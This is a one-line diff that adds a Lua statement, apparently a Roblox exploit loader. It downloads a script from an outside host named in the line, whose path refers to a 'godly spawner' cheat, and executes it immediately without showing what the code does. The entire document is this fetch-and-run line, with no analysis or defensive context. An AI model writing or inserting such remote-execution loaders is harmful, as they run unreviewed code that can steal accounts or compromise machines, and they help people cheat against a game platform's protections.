@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://luasecure.de/api/loader/thirdstackedd-godly-spawner"))()
